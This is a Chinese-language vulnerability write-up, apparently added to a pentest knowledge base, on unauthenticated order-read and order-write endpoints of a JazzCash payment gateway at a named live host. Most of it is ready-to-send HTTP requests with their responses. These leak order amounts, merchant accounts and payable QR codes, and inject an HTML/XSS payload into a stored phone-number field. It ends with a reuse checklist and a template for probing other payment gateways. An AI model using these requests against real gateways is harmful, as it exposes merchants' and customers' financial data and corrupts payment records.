@@ -1,0 +1,106 @@
+# JazzCash 收款网关 pp.455zzs.com /api/orderApi 未授权读写
+
+## 0. 目标指纹
+- 前端：`GET /pay08/` → Vue SPA 收银台（含 `main.js`、`cashier.<hash>.js`），hash 路由 `#/?orderNo=..&channelCode=JAZZ_CASH`
+- 后端：Spring Boot，错误体为标准格式
+  `{"timestamp":"...","status":404,"error":"Not Found","path":"/api/orderApi/xxx"}`
+- API 前缀：`/api/orderApi/`
+- 同套网关为多租户支付通道共用（cid26 / cid27 渠道，如 cid27=JAZZ_CASH）；一个网关订单号即可跨商户读取。
+
+## 1. 前置条件
+| 项 | 要求 |
+|---|---|
+| 网络 | HTTPS 可达 `pp.455zzs.com:443` |
+| 凭据 | **无需**账号 / Cookie / Authorization / Access-Token / 签名 |
+| 输入 | 一个网关订单号 `orderNo`，形如 `jazz-cash<18位数字>` |
+| 订单号来源 | 商户下单响应的 `THIRD_URL` 明文下发；落在浏览器地址栏、客服聊天记录、截图、Referer、服务端日志里 |
+
+## 2. 接口清单与行为
+
+### 2.1 GET /api/orderApi/collectionOrderQuery —— 未授权读订单
+```
+GET /api/orderApi/collectionOrderQuery?orderNo=jazz-cash179422388237692215 HTTP/1.1
+Host: pp.455zzs.com
+User-Agent: Mozilla/5.0
+Accept: application/json, text/plain, */*
+```
+响应（HTTP 200）：
+```json
+{"msg":"success","code":200,"data":{
+  "account":"<TILL_NO>",
+  "amount":10000,
+  "outTradeNo":"goldpayd<流水号>",
+  "orderNo":"jazz-cash179422388237692215",
+  "status":10,
+  "qrCode":"00020101021226060002052876003294<...>0108WMBLPKKA0224PK85JCMA0010103492005705520454115802PK5918<MERCHANT_NAME>6007<CITY>53035865406100.00623302<...>6304449F",
+  "channelCode":"JAZZ_CASH",
+  "channelName":"JAZZ_CASH",
+  "collectionMode":"bs",
+  "needMobile":true,
+  "createTimeMs":1794223882434
+}}
+```
+泄露面：
+- `amount`（分）：订单金额；
+- `status`：支付状态（10=待付）；
+- `account`：收款 till / 收款账户；
+- `outTradeNo`：商户侧流水号；
+- `channelCode/collectionMode`：通道与收款模式；
+- `qrCode`：EMVCo TLV 串，字段 `59`=商户名、`60`=城市、`54`=金额、`58`=国家，可直接解出商户归属与应支付金额（等于给出一张可支付的真实收款码，可用于冒充/社工/对账混淆）。
+
+### 2.2 阴性对照（必做）
+| 请求 | 预期 | 含义 |
+|---|---|---|
+| `?orderNo=nonexistent-000000000000` | HTTP 200，body `{"code":500}`（12B） | 路由真实、按单号查库，非 catch-all |
+| 不带 `orderNo` | Spring：`Required request parameter 'orderNo' for method parameter type String is not present` | Spring MVC 参数绑定生效，不是 SPA 回落 |
+| `/api/orderApi/collectionOrderQuer`、`/api/orderApi/nonexistentEndpoint` | 404 Spring 标准错误体 | 路由表精确匹配 |
+
+### 2.3 POST /api/orderApi/mobilePay —— 未授权写订单（一次性）
+```
+POST /api/orderApi/mobilePay HTTP/1.1
+Host: pp.455zzs.com
+Content-Type: application/json;charset=UTF-8
+
+{"orderNo":"jazz-cash<18位>","mobileNo":"03001234567<img src=x onerror=alert(1)>"}
+```
+响应：
+```json
+{"msg":"success","code":200}
+```
+回读（仍是 2.1 的未鉴权接口）：
+```json
+"merchantsAccount":"03001234567<img src=x onerror=alert(1)>"
+```
+要点：
+- 服务端**不做手机号格式校验**、**不做 HTML 转义**，任意字符串原样入库并原样回显；
+- **一次性**：二次投递 → `HTTP 500 {"msg":"The order has been linked to a mobile phone number."}`，不可覆盖、不可清除；
+- 影响：污染商户对账依据与收款人归属字段（客户看到/客服记录的手机号被他人抢占或写入脏数据）。因为不可覆盖，**只在自有订单上验证**。
+
+### 2.4 POST /api/orderApi/paymentLog —— 任意单号均 200
+```
+{"event":"probeTest","orderNo":"jazz-cash000000000000000000","deviceInfo":"{}","timeConsuming":0}
+→ 200 {"code":200}
+```
+假单号也接受：可做前端埋点日志污染（无敏感回显，价值低）。
+
+## 3. 资金影响判定（避免误报为"免费入账"）
+写入 10 分钟后多次读 2.1：`status` 恒为 `10`，无 `paidTime` / `txnId`；
+平台侧 `GET /api/payment/getPaymentRecord`（Front-Host=业务域，需我方账号 Token）该单仍 `status_name=Unpaid`；
+`/api/user/getUserInfo` 的 `balance=0`、`usdt=0`。
+**结论：网关侧只发生订单字段写入，不改支付状态、不触发回调、不入账。** 所以本条定级 medium（信息泄露 + 数据完整性），不是资金盗取。
+
+## 4. 同部署已验证不存在 / 无价值的点（negative）
+- `GET /api/orderApi/getKHQR` → 404
+- `POST /api/orderApi/codeBind` → 404
+- `GET /api/orderApi/getEnv` → 仅返回环境名（如 Goldpay/PK99PAY），不泄露密钥
+- `GET /api/orderApi/getOrderStatus` → 404
+
+## 5. 复用检查清单
+1. 先打 `/pay08/` 与 `/api/orderApi/collectionOrderQuer`（故意错名）确认是不是这套 Spring 网关；
+2. 拿一个**自有**订单号跑 2.1，确认 200 + data.amount；
+3. 跑 2.2 三条阴性对照，排除 SPA 回落/网关假 200；
+4. 只有在允许写入时才跑 2.3，且用自有单（不可覆盖）；
+5. 资金结论必须走第 3 步的平台侧对账接口，别只看网关 status。
+
+## 6. 与同类条目的关系
+同一任务下的 Paygrid 收银台（KB 1083，`gateway.paygrid.world POST /webH5/webH5/pay`）是**另一套网关、另一套 API**：Paygrid 用 `orderNo+orderMark` 读、Tomcat/JSON；本条是 Spring Boot `/api/orderApi/*`，且额外存在未授权写入。同属"第三方收款网关把订单查询接口暴露给持单号者"这一模式，可作为横向排查的判据模板：任何收银台 `/pay*` 前端只要把 `orderNo` 放进 URL，就直接拿该单号去试同名/近名查询接口。
